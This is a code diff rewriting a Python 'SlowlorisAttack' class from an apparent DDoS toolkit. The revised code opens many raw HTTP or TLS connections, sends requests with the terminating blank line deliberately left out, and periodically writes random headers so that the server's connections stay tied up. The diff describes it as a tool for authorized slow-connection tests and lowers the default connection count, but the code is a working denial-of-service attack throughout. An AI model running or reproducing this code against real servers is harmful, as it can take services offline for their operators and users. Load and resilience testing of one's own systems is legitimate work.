@@ -1,84 +1,107 @@
+from __future__ import annotations
+
 import asyncio
 import random
 import ssl
-from typing import Any
-
-import aiohttp
-import structlog
+import time
+from typing import Any, Optional
+from urllib.parse import urlsplit
 
 from attack.base import BaseAttacker
-
-logger = structlog.get_logger(__name__)
 
 
 class SlowlorisAttack(BaseAttacker):
     name = "slowloris"
-    description = "Slowloris attack: opens many connections and sends partial HTTP headers slowly"
+    description = "Partial HTTP header flow for controlled slow-connection tests"
 
     async def run(
         self,
         target: str,
-        port: int = 80,
-        connections: int = 200,
+        port: Optional[int] = None,
+        connections: int = 20,
         rate: int = 10,
-        timeout: int = 120,
+        timeout: float = 120,
+        header_interval: float = 5.0,
+        verify_tls: bool = True,
+        run_id: str = "",
         **kwargs: Any,
     ) -> None:
-        if not target.startswith(("http://", "https://")):
-            scheme = "https" if port == 443 else "http"
-            target_url = f"{scheme}://{target}:{port}"
-        else:
-            target_url = target
+        parsed = urlsplit(target if "://" in target else f"//{target}")
+        scheme = parsed.scheme or ("https" if port == 443 else "http")
+        host = parsed.hostname or target
+        destination_port = parsed.port or port or (443 if scheme == "https" else 80)
+        path = parsed.path or "/"
+        ssl_context = None
+        if scheme == "https":
+            ssl_context = ssl.create_default_context() if verify_tls else ssl._create_unverified_context()
+        durations: list[float] = []
+        error_types: dict[str, int] = {}
 
-        ssl_context = ssl.create_default_context()
-        ssl_context.check_hostname = False
-        ssl_context.verify_mode = ssl.CERT_NONE
-
-        active_connections: list[asyncio.Task] = []
-
-        async def hold_connection() -> None:
-            session = aiohttp.ClientSession(
-                timeout=aiohttp.ClientTimeout(total=None, sock_connect=10),
-                connector=aiohttp.TCPConnector(ssl=ssl_context, force_close=False),
-            )
+        async def hold_connection(index: int) -> None:
+            opened = time.monotonic()
+            writer: Optional[asyncio.StreamWriter] = None
             try:
-                async with session.get(
-                    target_url,
-                    headers={"User-Agent": f"Slowloris-{random.randint(1, 9999)}", "Connection": "keep-alive"},
-                    timeout=aiohttp.ClientTimeout(total=timeout, sock_read=timeout),
-                ) as resp:
-                    chunk_iter = resp.content.iter_chunked(1)
-                    while not self.session.is_stopped:
-                        await self.session._pause_event.wait()
-                        try:
-                            async for _ in chunk_iter:
-                                await asyncio.sleep(random.uniform(1.0, 5.0))
-                                self.session.stats.packets_sent += 1
-                                self.session.stats.bytes_sent += 1
-                        except Exception:
-                            self.session.stats.errors += 1
-                            break
-            except Exception:
+                reader, writer = await asyncio.wait_for(
+                    asyncio.open_connection(
+                        host,
+                        destination_port,
+                        ssl=ssl_context,
+                        server_hostname=host if ssl_context else None,
+                    ),
+                    timeout=min(10.0, timeout),
+                )
+                # Deliberately omit the final blank line. This is an actual partial
+                # request, not a slow response reader.
+                initial = (
+                    f"GET {path} HTTP/1.1\r\n"
+                    f"Host: {host}\r\n"
+                    "User-Agent: ddos-toolkit-authorized-slow-test/2\r\n"
+                    "Accept: */*\r\n"
+                    + (f"X-DDoS-Run-ID: {run_id}\r\n" if run_id else "")
+                ).encode()
+                writer.write(initial)
+                await writer.drain()
+                self.session.stats.requests_attempted += 1
+                self.session.stats.packets_sent += 1
+                self.session.stats.packets_local_sent += 1
+                self.session.stats.bytes_sent += len(initial)
+                while not self.session.is_stopped and time.monotonic() - opened < timeout:
+                    await self.session._pause_event.wait()
+                    header = f"X-Keep-{index}: {random.randint(1, 999999)}\r\n".encode()
+                    writer.write(header)
+                    await writer.drain()
+                    self.session.stats.bytes_sent += len(header)
+                    await asyncio.sleep(header_interval)
+                self.session.stats.passed_count += 1
+            except asyncio.TimeoutError:
                 self.session.stats.errors += 1
-                pass
+                error_types["timeout"] = error_types.get("timeout", 0) + 1
+            except (ConnectionError, OSError, ssl.SSLError) as exc:
+                self.session.stats.errors += 1
+                key = type(exc).__name__
+                error_types[key] = error_types.get(key, 0) + 1
             finally:
-                await session.close()
+                durations.append(time.monotonic() - opened)
+                if writer:
+                    writer.close()
+                    try:
+                        await writer.wait_closed()
+                    except (ConnectionError, ssl.SSLError):
+                        pass
 
-        async def connection_manager() -> None:
-            while not self.session.is_stopped:
-                await self.session._pause_event.wait()
-                while len(active_connections) < connections:
-                    task = asyncio.create_task(hold_connection())
-                    active_connections.append(task)
-                    await asyncio.sleep(0.01)
-                await asyncio.sleep(1.0)
-
-        manager = asyncio.create_task(connection_manager())
-
+        tasks = []
+        spawn_interval = 1.0 / max(1, rate)
+        for index in range(connections):
+            if self.session.is_stopped:
+                break
+            tasks.append(asyncio.create_task(hold_connection(index)))
+            await asyncio.sleep(spawn_interval)
+        self.session._connection_durations = durations
+        self.session._error_types = error_types
         try:
             await self.session.wait_for_stop()
         finally:
-            manager.cancel()
-            for task in active_connections:
+            for task in tasks:
                 task.cancel()
-            await asyncio.gather(manager, *active_connections, return_exceptions=True)
+            await asyncio.gather(*tasks, return_exceptions=True)
+            self.session.stats.error_types = dict(error_types)
